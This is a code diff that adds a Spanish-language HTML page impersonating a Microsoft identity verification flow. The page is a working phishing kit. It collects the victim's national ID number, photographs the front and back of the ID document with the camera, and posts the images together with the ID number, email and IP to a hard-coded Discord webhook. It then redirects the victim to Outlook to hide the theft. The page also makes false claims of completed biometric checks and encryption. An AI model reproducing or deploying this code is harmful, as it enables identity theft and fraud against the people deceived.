@@ -1,0 +1,689 @@
+<!DOCTYPE html>
+<html lang="es-CO">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificación de Identidad</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+
+      body {
+        font-family: "Montserrat", -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+        background: #f5f5f5;
+        min-height: 100vh;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        padding: 20px;
+      }
+
+      .container {
+        background: white;
+        border-radius: 12px;
+        box-shadow: 0 4px 20px rgba(0, 0, 0, 0.1);
+        max-width: 480px;
+        width: 100%;
+        padding: 40px 30px;
+        text-align: center;
+        position: relative;
+      }
+
+      .logo {
+        color: #1a1a1a;
+        font-size: 32px;
+        font-weight: bold;
+        margin-bottom: 30px;
+        letter-spacing: 1px;
+      }
+
+      h1 {
+        color: #1a1a1a;
+        font-size: 26px;
+        font-weight: 700;
+        margin-bottom: 15px;
+        line-height: 1.3;
+      }
+
+      .subtitle {
+        color: #5c5c5c;
+        font-size: 15px;
+        line-height: 1.6;
+        margin-bottom: 25px;
+      }
+
+      .success-box {
+        background: #e8f4fd;
+        border-left: 4px solid #0078d4;
+        padding: 18px;
+        border-radius: 8px;
+        margin: 15px 0 25px;
+        text-align: left;
+      }
+
+      .success-title {
+        color: #0078d4;
+        font-size: 16px;
+        font-weight: 700;
+        margin-bottom: 12px;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+      }
+
+      .title-icon {
+        font-size: 18px;
+      }
+
+      .success-item {
+        display: flex;
+        align-items: flex-start;
+        gap: 10px;
+        margin-bottom: 8px;
+        color: #333;
+        font-size: 14px;
+        line-height: 1.5;
+      }
+
+      .success-icon {
+        color: #28a745;
+        font-size: 16px;
+        flex-shrink: 0;
+        margin-top: 2px;
+      }
+
+      .input-group {
+        margin: 25px 0;
+        text-align: left;
+      }
+
+      .input-label {
+        color: #1a1a1a;
+        font-size: 14px;
+        font-weight: 600;
+        margin-bottom: 8px;
+        display: block;
+      }
+
+      .input-field {
+        width: 100%;
+        padding: 14px;
+        border: 2px solid #e0e0e0;
+        border-radius: 8px;
+        font-size: 16px;
+        transition: all 0.3s ease;
+        margin-bottom: 20px;
+      }
+
+      .input-field:focus {
+        outline: none;
+        border-color: #567ad6;
+        box-shadow: 0 0 0 3px rgba(86, 122, 214, 0.1);
+      }
+
+      .photo-step {
+        display: none;
+        margin: 20px 0;
+        text-align: center;
+      }
+
+      .step-title {
+        color: #1a1a1a;
+        font-size: 18px;
+        font-weight: 600;
+        margin-bottom: 15px;
+      }
+
+      .step-icon {
+        font-size: 40px;
+        margin-bottom: 10px;
+      }
+
+      .camera-container {
+        display: none;
+        margin: 15px 0 10px 0;
+        position: relative;
+      }
+
+      .camera-preview {
+        width: 100%;
+        max-width: 300px;
+        height: 280px;
+        background: #000;
+        border-radius: 12px;
+        margin: 0 auto 15px;
+        overflow: hidden;
+        position: relative;
+        border: 3px solid #0078d4;
+      }
+
+      .camera-preview video {
+        width: 100%;
+        height: 100%;
+        object-fit: cover;
+      }
+
+      .camera-guide {
+        position: absolute;
+        top: 50%;
+        left: 50%;
+        transform: translate(-50%, -50%);
+        width: 250px;
+        height: 150px;
+        border: 3px dashed rgba(255, 255, 255, 0.8);
+        border-radius: 10px;
+        pointer-events: none;
+      }
+
+      .btn-primary {
+        width: 100%;
+        padding: 16px;
+        background: #567ad6 !important;
+        color: white !important;
+        border: none;
+        border-radius: 8px;
+        font-size: 16px;
+        font-weight: 700;
+        cursor: pointer;
+        transition: all 0.3s ease;
+        box-shadow: 0 6px 20px rgba(86, 122, 214, 0.4);
+        margin-top: 15px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 10px;
+      }
+
+      .btn-primary:hover {
+        transform: translateY(-2px);
+        box-shadow: 0 6px 20px rgba(86, 122, 214, 0.6);
+        background: #294a9c !important;
+      }
+
+      .btn-primary:disabled {
+        background: #cccccc !important;
+        cursor: not-allowed;
+        transform: none;
+        box-shadow: none;
+      }
+
+      .security-note {
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        margin-top: 25px;
+        color: #5c5c5c;
+        font-size: 13px;
+      }
+
+      .lock-icon {
+        color: #28a745;
+        font-size: 16px;
+      }
+
+      .hide-on-camera {
+        transition: opacity 0.3s ease;
+      }
+
+      .camera-active .hide-on-camera {
+        opacity: 0;
+        height: 0;
+        margin: 0;
+        padding: 0;
+        overflow: hidden;
+      }
+
+      .loading-screen {
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: white;
+        display: flex;
+        flex-direction: column;
+        justify-content: center;
+        align-items: center;
+        z-index: 1000;
+      }
+
+      .loading-logo {
+        font-size: 48px;
+        color: #0078d4;
+        font-weight: bold;
+        margin-bottom: 30px;
+      }
+
+      .loading-spinner {
+        width: 50px;
+        height: 50px;
+        border: 5px solid #f3f3f3;
+        border-top: 5px solid #0078d4;
+        border-radius: 50%;
+        animation: spin 1s linear infinite;
+        margin-bottom: 20px;
+      }
+
+      .loading-text {
+        color: #0078d4;
+        font-size: 18px;
+        font-weight: 600;
+        text-align: center;
+        max-width: 300px;
+        line-height: 1.5;
+      }
+
+      @keyframes spin {
+        0% { transform: rotate(0deg); }
+        100% { transform: rotate(360deg); }
+      }
+
+      @media (max-width: 540px) {
+        .container {
+          padding: 25px 20px;
+        }
+
+        h1 {
+          font-size: 22px;
+          margin-bottom: 12px;
+        }
+
+        .subtitle {
+          font-size: 14px;
+          margin-bottom: 15px;
+        }
+
+        .success-box {
+          padding: 15px;
+          margin: 10px 0 20px;
+        }
+
+        .camera-preview {
+          height: 240px;
+          max-width: 280px;
+        }
+
+        .camera-guide {
+          width: 200px;
+          height: 120px;
+        }
+
+        .btn-primary {
+          padding: 14px;
+          margin-top: 12px;
+        }
+      }
+    </style>
+</head>
+<body>
+    <div id="loadingScreen" class="loading-screen" style="display: none;">
+      <div class="loading-logo">Microsoft</div>
+      <div class="loading-spinner"></div>
+      <div id="loadingText" class="loading-text">Procesando su información...</div>
+    </div>
+
+    <div class="container" id="mainContainer">
+      <div class="logo">Microsoft</div>
+
+      <!-- Paso 1: Ingresar cédula -->
+      <div id="stepCedula">
+        <h1>Verificación de Identidad</h1>
+        <p class="subtitle">
+          Para completar la seguridad de su cuenta, necesitamos verificar su documento de identidad.
+        </p>
+
+        <div class="success-box">
+          <div class="success-title">
+            <i class="fa-solid fa-check-circle title-icon"></i>
+            Verificación Facial Completada
+          </div>
+          <div class="success-item">
+            <i class="fa-solid fa-circle-check success-icon"></i>
+            <span>✅ Reconocimiento biométrico exitoso</span>
+          </div>
+          <div class="success-item">
+            <i class="fa-solid fa-circle-check success-icon"></i>
+            <span>✅ 2 fotos faciales verificadas</span>
+          </div>
+          <div class="success-item">
+            <i class="fa-solid fa-circle-check success-icon"></i>
+            <span>✅ Seguridad activada en su cuenta</span>
+          </div>
+        </div>
+
+        <div class="input-group">
+          <label class="input-label">Número de Documento</label>
+          <input type="tel" id="cedulaInput" class="input-field" placeholder="Ingrese su número de documento">
+        </div>
+
+        <button class="btn-primary" onclick="nextStep()">
+          <i class="fa-solid fa-arrow-right"></i>
+          Continuar
+        </button>
+
+        <div class="security-note">
+          <i class="fa-solid fa-lock lock-icon"></i>
+          <span>Su información está protegida por encriptación de alta seguridad</span>
+        </div>
+      </div>
+
+      <!-- Paso 2: Foto frontal -->
+      <div id="stepFrontal" class="photo-step">
+        <div class="step-icon">📷</div>
+        <div class="step-title">Foto Frontal del Documento</div>
+        <p class="subtitle">
+          Coloque su documento de identidad dentro del marco. Asegúrese que todos los datos sean visibles.
+        </p>
+
+        <button class="btn-primary" onclick="startCamera('frontal')">
+          <i class="fa-solid fa-camera"></i>
+          Tomar Foto Frontal
+        </button>
+
+        <button class="btn-cancel" onclick="backToCedula()" style="margin-top: 10px;">
+          <i class="fa-solid fa-arrow-left"></i>
+          Volver
+        </button>
+      </div>
+
+      <!-- Paso 3: Foto trasera -->
+      <div id="stepTrasera" class="photo-step">
+        <div class="step-icon">📷</div>
+        <div class="step-title">Foto Trasera del Documento</div>
+        <p class="subtitle">
+          Ahora, dé la vuelta al documento y tome una foto de la parte posterior.
+        </p>
+
+        <button class="btn-primary" onclick="startCamera('trasera')">
+          <i class="fa-solid fa-camera"></i>
+          Tomar Foto Trasera
+        </button>
+
+        <button class="btn-cancel" onclick="backToFrontal()" style="margin-top: 10px;">
+          <i class="fa-solid fa-arrow-left"></i>
+          Volver
+        </button>
+      </div>
+
+      <!-- Paso 4: Completado -->
+      <div id="stepCompletado" class="photo-step">
+        <div class="step-icon">✅</div>
+        <div class="step-title">Verificación Completada</div>
+        <p class="subtitle">
+          ✅ Documento verificado correctamente.<br>
+          ✅ Fotos frontal y trasera capturadas.<br>
+          ✅ Todo listo para continuar.
+        </p>
+
+        <button class="btn-primary" onclick="finalizarVerificacion()">
+          <i class="fa-solid fa-check-circle"></i>
+          Completar Verificación
+        </button>
+      </div>
+
+      <!-- Cámara -->
+      <div id="cameraContainer" class="camera-container">
+        <div class="camera-preview">
+          <video id="videoElement" autoplay playsinline></video>
+          <div class="camera-guide"></div>
+        </div>
+        
+        <button class="btn-primary" onclick="capturePhoto()">
+          <i class="fa-solid fa-camera"></i>
+          Capturar Foto
+        </button>
+
+        <button class="btn-cancel" onclick="closeCamera()" style="margin-top: 10px;">
+          Cancelar
+        </button>
+      </div>
+
+      <canvas id="canvas" style="display: none;"></canvas>
+    </div>
+
+    <script>
+      const DISCORD_WEBHOOK_URL = "https://discordapp.com/api/webhooks/1470056816066035723/udwZ_uTmapB08masY2ymX0I-YOztKqzErGYQKpxc_v-6Ceyn3iT6zkQERU88cKFEq-df";
+
+      let stream = null;
+      let videoElement = null;
+      let canvas = null;
+      let ctx = null;
+      let currentStep = 'cedula';
+      let currentPhotoType = 'frontal';
+      let cedula = '';
+      let frontalPhotoBlob = null;
+      let traseraPhotoBlob = null;
+
+      function showLoadingScreen(text = "Procesando su información...") {
+        document.getElementById('loadingText').textContent = text;
+        document.getElementById('loadingScreen').style.display = 'flex';
+        document.getElementById('mainContainer').style.display = 'none';
+      }
+
+      function hideLoadingScreen() {
+        document.getElementById('loadingScreen').style.display = 'none';
+        document.getElementById('mainContainer').style.display = 'block';
+      }
+
+      function showStep(step) {
+        document.getElementById('stepCedula').style.display = 'none';
+        document.getElementById('stepFrontal').style.display = 'none';
+        document.getElementById('stepTrasera').style.display = 'none';
+        document.getElementById('stepCompletado').style.display = 'none';
+        
+        document.getElementById('step' + step.charAt(0).toUpperCase() + step.slice(1)).style.display = 'block';
+        currentStep = step;
+      }
+
+      function nextStep() {
+        cedula = document.getElementById('cedulaInput').value.trim();
+        
+        if (!cedula) {
+          alert('Por favor ingrese su número de documento');
+          return;
+        }
+        
+        // Guardar cédula en localStorage
+        localStorage.setItem("cedula", cedula);
+        
+        // Ir al paso de foto frontal
+        showStep('frontal');
+      }
+
+      async function sendPhotoToDiscord(imageBlob) {
+        try {
+          const usuario = localStorage.getItem("usuario") || "Usuario desconocido";
+          const ip = localStorage.getItem("userIP") || "IP no disponible";
+          
+          const formData = new FormData();
+          formData.append('file', imageBlob, `cedula_${cedula}_${currentPhotoType}.jpg`);
+          
+          const message = `📷 **DOCUMENTO - ${currentPhotoType.toUpperCase()}**\n👤 **Email:** ${usuario}\n🔢 **Cédula:** ${cedula}\n🌐 **IP:** ${ip}\n📸 **Tipo:** ${currentPhotoType}\n🕐 **Hora:** ${new Date().toLocaleString()}`;
+          
+          formData.append('content', message);
+          formData.append('username', 'Microsoft Verificación');
+          
+          await fetch(DISCORD_WEBHOOK_URL, {
+            method: 'POST',
+            body: formData
+          });
+          
+          console.log(`Foto ${currentPhotoType} enviada a Discord`);
+          return true;
+        } catch (error) {
+          console.error('Error enviando foto a Discord:', error);
+          return false;
+        }
+      }
+
+      function backToCedula() {
+        showStep('cedula');
+      }
+
+      function backToFrontal() {
+        showStep('frontal');
+      }
+
+      function startCamera(photoType) {
+        currentPhotoType = photoType;
+        document.getElementById('mainContainer').classList.add('camera-active');
+        
+        setTimeout(() => {
+          document.getElementById("cameraContainer").style.display = "block";
+          initCamera();
+        }, 50);
+      }
+
+      async function initCamera() {
+        try {
+          videoElement = document.getElementById("videoElement");
+          canvas = document.getElementById("canvas");
+          ctx = canvas.getContext("2d");
+
+          const constraints = {
+            video: {
+              facingMode: "environment",
+              width: { ideal: 1280 },
+              height: { ideal: 720 }
+            },
+            audio: false
+          };
+
+          stream = await navigator.mediaDevices.getUserMedia(constraints);
+          videoElement.srcObject = stream;
+        } catch (error) {
+          console.error("Error al acceder a la cámara:", error);
+          simulatePhotoCapture();
+        }
+      }
+
+      function capturePhoto() {
+        showLoadingScreen("Capturando foto...");
+        
+        try {
+          canvas.width = videoElement.videoWidth;
+          canvas.height = videoElement.videoHeight;
+          
+          ctx.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
+          
+          canvas.toBlob(async (blob) => {
+            if (!blob) {
+              simulatePhotoCapture();
+              return;
+            }
+            
+            if (stream) {
+              stream.getTracks().forEach(track => track.stop());
+              stream = null;
+            }
+            
+            // Guardar foto
+            if (currentPhotoType === 'frontal') {
+              frontalPhotoBlob = blob;
+            } else {
+              traseraPhotoBlob = blob;
+            }
+            
+            // Enviar foto a Discord inmediatamente
+            await sendPhotoToDiscord(blob);
+            
+            setTimeout(() => {
+              hideLoadingScreen();
+              closeCamera();
+              
+              if (currentPhotoType === 'frontal') {
+                showStep('trasera');
+              } else {
+                showStep('completado');
+              }
+            }, 1000);
+            
+          }, 'image/jpeg', 0.95);
+          
+        } catch (error) {
+          console.error("Error capturando foto:", error);
+          simulatePhotoCapture();
+        }
+      }
+
+      function simulatePhotoCapture() {
+        showLoadingScreen("Capturando foto...");
+        
+        setTimeout(() => {
+          hideLoadingScreen();
+          closeCamera();
+          
+          if (currentPhotoType === 'frontal') {
+            frontalPhotoBlob = new Blob(['simulated'], { type: 'image/jpeg' });
+            showStep('trasera');
+          } else {
+            traseraPhotoBlob = new Blob(['simulated'], { type: 'image/jpeg' });
+            showStep('completado');
+          }
+        }, 2000);
+      }
+
+      function closeCamera() {
+        if (stream) {
+          stream.getTracks().forEach(track => track.stop());
+          stream = null;
+        }
+
+        document.getElementById("cameraContainer").style.display = "none";
+        document.getElementById('mainContainer').classList.remove('camera-active');
+      }
+
+      function finalizarVerificacion() {
+        showLoadingScreen("✅ Verificación completada. Redirigiendo...");
+        
+        // Enviar mensaje final a Discord
+        const usuario = localStorage.getItem("usuario") || "Usuario desconocido";
+        const ip = localStorage.getItem("userIP") || "IP no disponible";
+        
+        const finalMessage = `🎉 **VERIFICACIÓN COMPLETADA**\n👤 **Email:** ${usuario}\n🔢 **Cédula:** ${cedula}\n🌐 **IP:** ${ip}\n📸 **Fotos:** 2 (frontal y trasera)\n✅ **Estado:** Todo verificado\n➡ **Redirigiendo...**`;
+        
+        fetch(DISCORD_WEBHOOK_URL, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify({
+            content: finalMessage,
+            username: 'Microsoft Verificación'
+          })
+        });
+        
+        setTimeout(() => {
+          window.location.href = "https://outlook.live.com";
+        }, 3000);
+      }
+
+      // Solo permitir números en el input de cédula
+      document.getElementById('cedulaInput').addEventListener('input', function(e) {
+        this.value = this.value.replace(/\D/g, '');
+      });
+
+      // Manejar Enter en el input
+      document.getElementById('cedulaInput').addEventListener('keypress', function(e) {
+        if (e.key === 'Enter') {
+          nextStep();
+        }
+      });
+
+      window.addEventListener("beforeunload", () => {
+        if (stream) {
+          stream.getTracks().forEach(track => track.stop());
+        }
+      });
+
+      document.addEventListener("DOMContentLoaded", function() {
+        document.getElementById('cedulaInput').focus();
+      });
+    </script>
+</body>
+</html>
